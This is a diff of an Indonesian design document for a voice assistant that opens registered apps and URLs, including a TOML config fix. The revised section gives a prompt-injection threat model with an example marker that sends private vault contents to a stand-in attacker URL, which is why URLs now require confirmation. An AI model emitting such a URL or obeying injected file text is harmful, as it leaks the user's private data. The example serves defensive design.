@@ -20,13 +20,20 @@ terbukti tidak bisa dipercaya (lihat bagian 3).
 - **Nama aplikasi datang dari pengguna, bukan dari model.** Model hanya
   memilih dari daftar yang sudah ditulis pengguna di config; ia tidak pernah
   menyebut path executable.
-- **Tanpa dialog konfirmasi.** Diputuskan pengguna saat brainstorming
+- **Aplikasi dibuka tanpa dialog.** Diputuskan pengguna saat brainstorming
   2026-09-08: aplikasi yang sudah didaftarkan sendiri berarti sudah
   diizinkan, dan alur suara harus tetap cepat. Salah dengar yang namanya
   tidak ada di daftar cukup dijawab "tidak kenal aplikasi itu".
-- **URL bebas, aplikasi tidak.** Juga diputuskan pengguna: membuka URL di
-  browser risikonya rendah karena browser punya sandbox sendiri, sementara
-  menjalankan program sembarangan tidak.
+- **URL SELALU dikonfirmasi.** Awalnya diputuskan bebas tanpa dialog, dengan
+  alasan browser punya sandbox sendiri. **Alasan itu keliru dan direvisi
+  2026-09-08 setelah tinjauan kode**: ancamannya bukan situsnya berbahaya,
+  melainkan alamatnya sendiri bisa MEMBAWA DATA KELUAR. Model masih punya
+  `Read`, dan `main.py` menyisipkan isi vault pribadi ke setiap prompt —
+  suntikan perintah di berkas mana pun yang dibaca model bisa menghasilkan
+  `[BUKA https://penyerang/?data=<isi vault>]`, dan karena penandanya dibuang
+  sebelum diucapkan, tidak ada satu pun tanda yang terlihat atau terdengar.
+  Dialog konfirmasi menampilkan URL lengkapnya, jadi upaya semacam itu
+  terlihat. Tidak ada cara bertanya berarti tidak dibuka.
 - **Tidak ada dependensi baru.** `subprocess`, `shutil`, dan `webbrowser`
   semuanya pustaka standar Python. Biaya Rp 0, sesuai batasan anggaran
   pengguna.
@@ -127,10 +134,16 @@ Bagian baru di `config/lyra.toml`:
 
 ```toml
 [aplikasi]
-chrome = "C:\\Program Files\\Google\\Chrome\\Application\\chrome.exe"
+chrome = "C:/Program Files/Google/Chrome/Application/chrome.exe"
 vscode = "code"
 notepad = "notepad.exe"
 ```
+
+**Garis miring depan, bukan backslash.** `_simpan()` menulis nilainya sebagai
+string TOML biasa, dan backslash mentah di situ membuat seluruh berkas tidak
+bisa diurai — LYRA gagal menyala, bukan sekadar kehilangan satu setelan.
+Kuncinya juga ikut dikutip, karena `"google chrome" = "..."` sah di TOML dan
+merusak berkas dengan cara yang sama kalau ditulis ulang tanpa kutip.
 
 **`_simpan()` di `config.py` WAJIB ikut diubah.** `config.py` menulis ulang
 seluruh TOML dengan tangan; bagian yang cuma ditambahkan ke `muat()` akan
